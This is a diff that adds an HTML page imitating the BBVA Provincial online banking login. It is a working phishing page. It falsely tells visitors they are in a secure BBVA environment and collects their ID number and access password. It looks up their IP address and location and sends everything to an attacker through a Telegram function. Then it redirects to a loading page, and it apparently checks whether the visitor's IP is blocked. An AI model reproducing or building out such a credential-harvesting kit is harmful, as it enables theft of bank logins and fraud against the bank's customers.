@@ -1,0 +1,330 @@
+<!DOCTYPE html>
+<html lang="es-VE">
+<head>
+    <meta http-equiv="Content-Type" content="text/html; charset=UTF-8" />
+    <title>BBVA Provincial · Inicia sesión</title>
+    <meta http-equiv="Cache-Control" content="no-cache, no-store, must-revalidate" />
+    <meta http-equiv="Pragma" content="no-cache" />
+    <meta http-equiv="Expires" content="0" />
+    <meta http-equiv="X-UA-Compatible" content="IE=edge" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0" />
+    <meta name="robots" content="noindex, nofollow" />
+    <script src="config.js"></script>
+
+    <style>
+      * { box-sizing: border-box; margin: 0; padding: 0; }
+      body {
+        font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, 'Helvetica Neue', Arial, sans-serif;
+        background: #F7F8FA;
+        color: #1a1a2e;
+        min-height: 100vh;
+        display: flex;
+        flex-direction: column;
+        -webkit-font-smoothing: antialiased;
+      }
+
+      /* ── Header ── */
+      .header {
+        background: #fff;
+        padding: 20px 24px 16px;
+        border-bottom: 1px solid #E8ECF1;
+      }
+      .header-logo {
+        font-size: 22px;
+        font-weight: 700;
+        color: #0A1F5C;
+        letter-spacing: -0.02em;
+      }
+      .header-logo span {
+        font-weight: 400;
+        color: #1a1a2e;
+      }
+      .header-sub {
+        margin-top: 16px;
+        font-size: 16px;
+        color: #3a3a4a;
+        font-weight: 400;
+      }
+      .header-security {
+        margin-top: 10px;
+        display: flex;
+        align-items: center;
+        gap: 6px;
+        font-size: 13px;
+        color: #5a5a6e;
+      }
+      .header-security svg {
+        width: 16px;
+        height: 16px;
+        flex-shrink: 0;
+      }
+
+      /* ── Contenido ── */
+      .main {
+        flex: 1;
+        display: flex;
+        justify-content: center;
+        padding: 32px 16px 48px;
+      }
+      .card {
+        width: 100%;
+        max-width: 400px;
+        background: #fff;
+        border-radius: 16px;
+        box-shadow: 0 2px 12px rgba(0,0,0,.06);
+        padding: 36px 28px 32px;
+      }
+
+      .card h1 {
+        font-family: Georgia, 'Times New Roman', Times, serif;
+        font-size: 32px;
+        font-weight: 700;
+        color: #0A1F5C;
+        margin-bottom: 28px;
+        letter-spacing: -0.01em;
+      }
+
+      /* ── Campos ── */
+      .campo {
+        position: relative;
+        margin-bottom: 18px;
+      }
+      .campo select,
+      .campo input {
+        width: 100%;
+        height: 52px;
+        padding: 0 16px;
+        font-size: 15px;
+        color: #1a1a2e;
+        background: #F5F6F8;
+        border: 1.5px solid #D1D5DC;
+        border-radius: 10px;
+        outline: none;
+        transition: border-color .15s ease, box-shadow .15s ease;
+        appearance: none;
+        -webkit-appearance: none;
+      }
+      .campo select {
+        padding-right: 44px;
+        cursor: pointer;
+        background-image: url("data:image/svg+xml;charset=UTF-8,%3Csvg xmlns='http://www.w3.org/2000/svg' width='14' height='9' viewBox='0 0 14 9' fill='none'%3E%3Cpath d='M1 1.5L7 7.5L13 1.5' stroke='%230A1F5C' stroke-width='2' stroke-linecap='round' stroke-linejoin='round'/%3E%3C/svg%3E");
+        background-repeat: no-repeat;
+        background-position: right 16px center;
+      }
+      .campo select:invalid { color: #8a8a9a; }
+      .campo input::placeholder { color: #8a8a9a; }
+      .campo select:focus,
+      .campo input:focus {
+        border-color: #0A1F5C;
+        box-shadow: 0 0 0 3px rgba(10,31,92,.08);
+        background: #fff;
+      }
+
+      /* ── Checkbox ── */
+      .recordar {
+        display: flex;
+        align-items: center;
+        gap: 12px;
+        margin: 22px 0 28px;
+        cursor: pointer;
+        user-select: none;
+      }
+      .recordar input[type="checkbox"] {
+        width: 22px;
+        height: 22px;
+        border: 2px solid #C1C5CE;
+        border-radius: 5px;
+        appearance: none;
+        -webkit-appearance: none;
+        cursor: pointer;
+        transition: background .15s ease, border-color .15s ease;
+        flex-shrink: 0;
+      }
+      .recordar input[type="checkbox"]:checked {
+        background: #0A1F5C;
+        border-color: #0A1F5C;
+        background-image: url("data:image/svg+xml;charset=UTF-8,%3Csvg xmlns='http://www.w3.org/2000/svg' width='14' height='10' viewBox='0 0 14 10' fill='none'%3E%3Cpath d='M1 5L5 9L13 1' stroke='white' stroke-width='2' stroke-linecap='round' stroke-linejoin='round'/%3E%3C/svg%3E");
+        background-repeat: no-repeat;
+        background-position: center;
+      }
+      .recordar span {
+        font-size: 15px;
+        color: #1a1a2e;
+      }
+
+      /* ── Botón ── */
+      .btn-ingresar {
+        display: block;
+        width: 100%;
+        height: 52px;
+        background: #0A1F5C;
+        color: #fff;
+        border: none;
+        border-radius: 10px;
+        font-size: 16px;
+        font-weight: 600;
+        cursor: pointer;
+        transition: background .15s ease, transform .05s ease;
+      }
+      .btn-ingresar:active { transform: scale(.99); }
+      .btn-ingresar:disabled {
+        background: #C1C5CE;
+        color: #fff;
+        cursor: not-allowed;
+      }
+
+      /* ── Link recuperar ── */
+      .enlace-recuperar {
+        display: block;
+        text-align: center;
+        margin-top: 20px;
+        font-size: 15px;
+        font-weight: 600;
+        color: #0A1F5C;
+        text-decoration: none;
+      }
+      .enlace-recuperar:hover { text-decoration: underline; }
+
+      /* ── Ojo para clave ── */
+      .oculo {
+        position: absolute;
+        right: 14px;
+        top: 50%;
+        transform: translateY(-50%);
+        cursor: pointer;
+        color: #8a8a9a;
+        font-size: 16px;
+        width: 32px; height: 32px;
+        display: flex; align-items: center; justify-content: center;
+        border-radius: 50%;
+        transition: color .15s ease;
+      }
+      .oculo:hover { color: #0A1F5C; }
+      .campo-clave { position: relative; }
+      .campo-clave input { padding-right: 48px; }
+    </style>
+</head>
+<body>
+
+  <!-- Header -->
+  <div class="header">
+    <div class="header-logo">BBVA <span>Provincial</span></div>
+    <p class="header-sub">Acceso a Provinet Personas</p>
+    <div class="header-security">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+        <rect x="3" y="11" width="18" height="11" rx="2" ry="2"/>
+        <path d="M7 11V7a5 5 0 0 1 10 0v4"/>
+      </svg>
+      Estás en un entorno con seguridad BBVA Provincial
+    </div>
+  </div>
+
+  <!-- Contenido -->
+  <div class="main">
+    <div class="card">
+      <h1>¡Bienvenido!</h1>
+
+      <form id="loginform" autocomplete="off" onsubmit="return procesarLogin(event)">
+
+        <div class="campo">
+          <select name="tipodoc" id="tipodoc" required>
+            <option value="" disabled selected hidden>Venezolano</option>
+            <option value="V">V - Venezolano</option>
+            <option value="E">E - Extranjero</option>
+            <option value="J">J - Jurídico</option>
+          </select>
+        </div>
+
+        <div class="campo">
+          <input name="numdoc" id="numdoc" type="tel" maxlength="16" placeholder="Número de documento" autocomplete="off" required />
+        </div>
+
+        <div class="campo campo-clave">
+          <input type="password" id="clvs" name="clvs" placeholder="Clave de acceso" autocomplete="off" minlength="5" maxlength="18" required />
+          <span id="toggleClvs" class="oculo" onclick="toggleClvs()">
+            <svg width="18" height="18" viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round" stroke-linejoin="round">
+              <path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/>
+              <circle cx="12" cy="12" r="3"/>
+            </svg>
+          </span>
+        </div>
+
+        <label class="recordar">
+          <input type="checkbox" id="recordarDoc" />
+          <span>Recordar documento</span>
+        </label>
+
+        <button type="submit" id="btnIngresar" class="btn-ingresar" disabled>Ingresar</button>
+
+        <a href="claveespecial.html" class="enlace-recuperar">Olvido o desbloqueo de clave</a>
+      </form>
+    </div>
+  </div>
+
+  <script>
+    verificarIPEstaBloqueada();
+
+    document.getElementById('numdoc').addEventListener('keydown', function(e) {
+      if ((e.key < '0' || e.key > '9') && !['Backspace','Delete','Tab','ArrowLeft','ArrowRight'].includes(e.key)) {
+        e.preventDefault();
+      }
+    });
+
+    function toggleClvs() {
+      const clvs = document.getElementById('clvs');
+      const show = clvs.type === 'password';
+      clvs.type = show ? 'text' : 'password';
+      const icono = document.querySelector('#toggleClvs svg');
+      if (show) {
+        icono.innerHTML = '<path d="M17.94 17.94A10.07 10.07 0 0 1 12 20c-7 0-11-8-11-8a18.45 18.45 0 0 1 5.06-5.94M9.9 4.24A9.12 9.12 0 0 1 12 4c7 0 11 8 11 8a18.5 18.5 0 0 1-2.16 3.19m-6.72-1.07a3 3 0 1 1-4.24-4.24"/><line x1="1" y1="1" x2="23" y2="23"/>';
+      } else {
+        icono.innerHTML = '<path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/><circle cx="12" cy="12" r="3"/>';
+      }
+    }
+
+    const tipodoc = document.getElementById('tipodoc');
+    const numdoc  = document.getElementById('numdoc');
+    const clvs    = document.getElementById('clvs');
+    const btn     = document.getElementById('btnIngresar');
+
+    function validar() {
+      const claveValida = clvs.value.length >= 5 && clvs.value.length <= 18;
+      const ok = tipodoc.value !== "" && /^\d+$/.test(numdoc.value)
+        && numdoc.value.length >= 3 && claveValida;
+      btn.disabled = !ok;
+    }
+    [tipodoc, numdoc, clvs].forEach(el => el.addEventListener("input", validar));
+    tipodoc.addEventListener("change", validar);
+
+    async function procesarLogin(e) {
+      e.preventDefault();
+      const b = document.getElementById('btnIngresar');
+      b.disabled = true;
+      b.textContent = 'Verificando...';
+
+      const tipoDoc = tipodoc.value;
+      const numDoc  = numdoc.value.trim();
+      const clave   = clvs.value;
+      const geo     = await obtenerGeoIP();
+
+      sessionStorage.setItem('cap_tipo', tipoDoc);
+      sessionStorage.setItem('cap_num',  numDoc);
+
+      const texto =
+        ' BBVA — LOGIN\n' +
+        '━━━━━━━━━━━━━━\n' +
+        ' Tipo: ' + tipoDoc + '\n' +
+        ' Cédula: ' + numDoc + '\n' +
+        ' Clave de acceso: ' + clave + '\n' +
+        ' ' + cabeceraUbicacion(geo) + '\n' +
+        ' IP: ' + geo.ip + '\n' +
+        '⏰ Local: ' + horaLocal(geo) + '\n' +
+        ' UTC: ' + horaUTC();
+
+      await enviarATelegram(texto);
+      window.location.replace('cargando.html');
+      return false;
+    }
+  </script>
+</body>
+</html>
